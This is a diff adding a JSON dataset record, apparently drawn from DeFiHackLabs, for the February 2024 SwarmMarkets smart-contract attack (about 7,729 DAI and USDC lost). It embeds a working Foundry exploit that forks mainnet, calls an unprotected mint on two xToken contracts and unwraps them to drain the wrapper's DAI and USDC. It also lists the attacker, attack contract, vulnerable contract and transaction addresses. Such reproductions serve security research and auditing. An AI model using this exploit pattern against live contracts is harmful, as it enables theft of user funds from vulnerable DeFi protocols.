@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240201_swarmmarkets",
+  "slug": "swarmmarkets_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "SwarmMarkets",
+  "attack_date": "2024-02-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "SwarmMarkets - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\n// @KeyInfo - Total Lost : ~7729 $DAI $USDC\n// Attacker : https://etherscan.io/address/0x38f68f119243adbca187e1ef64344ed475a8c69c\n// Attack Contract : https://etherscan.io/address/0x3aa228a80f50763045bdfc45012da124bd0a6809\n// Vulnerable Contract : https://etherscan.io/address/0x2b9dc65253c035eb21778cb3898eab5a0ada0cce\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0xa4d7ee2ddb9db06961a17e2a5ae71743a266bcb720be138670f4a10e8dfc13e9\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IXTOKEN {\n    function mint(address account, uint256 amount) external;\n    function burnFrom(address account, uint256 amount) external;\n}\n\ninterface IXTOKENWrapper {\n    function unwrap(address _xToken, uint256 _amount) external;\n}\n\ninterface IPROXY {\n    function register(address addr, address _token, address _xToken) external;\n}\n\ncontract ContractTest is Test {\n    event TokenBalance(string key, uint256 val);\n\n    IXTOKEN XTOKEN = IXTOKEN(0xD08E245Fdb3f1504aea4056e2C71615DA7001440);\n    IXTOKEN XTOKEN2 = IXTOKEN(0x0a3fbF5B4cF80DB51fCAe21efe63f6a36D45d2B2);\n    IXTOKENWrapper wrapper = IXTOKENWrapper(0x2b9dc65253c035Eb21778cB3898eab5A0AdA0cCe);\n    IERC20 DAI = IERC20(0x6B175474E89094C44Da98b954EedeAC495271d0F);\n    IERC20 USDC = IERC20(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 19_286_457 - 1);\n        vm.label(address(XTOKEN), \"XTOKEN\");\n        vm.label(address(XTOKEN2), \"XTOKEN2\");\n        vm.label(address(wrapper), \"wrapper\");\n        vm.label(address(DAI), \"DAI\");\n        vm.label(address(USDC), \"USDC\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"Attacker DAI balance before attack:\", DAI.balanceOf(address(this)), 18);\n        emit log_named_decimal_uint(\"Attacker USDC balance before attack:\", DAI.balanceOf(address(this)), 18);\n        XTOKEN.mint(address(this), DAI.balanceOf(address(wrapper)));\n        XTOKEN2.mint(address(this), USDC.balanceOf(address(wrapper)));\n        wrapper.unwrap(address(XTOKEN), DAI.balanceOf(address(wrapper)));\n        wrapper.unwrap(address(XTOKEN2), USDC.balanceOf(address(wrapper)));\n        emit log_named_decimal_uint(\"Attacker DAI balance after attack:\", DAI.balanceOf(address(this)), 18);\n        emit log_named_decimal_uint(\"Attacker USDC balance after attack:\", DAI.balanceOf(address(this)), 18);\n    }\n\n    fallback() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-02/SwarmMarkets_exp.sol",
+    "is_unlisted": true
+  }
+}
